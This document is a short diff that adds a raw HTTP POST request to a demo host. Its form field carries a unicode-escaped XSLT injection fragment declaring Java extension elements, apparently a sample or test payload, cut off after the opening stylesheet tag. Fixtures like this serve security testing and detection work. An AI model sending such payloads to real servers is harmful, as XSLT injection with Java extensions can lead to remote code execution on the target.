@@ -1,0 +1,7 @@
+POST /submit HTTP/1.1
+Host: demo.example.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 99
+Connection: close
+
+page=\u003Cxsl:stylesheet version=\u00222.0\u0022 extension-element-prefixes=\u0022java\u0022\u003E
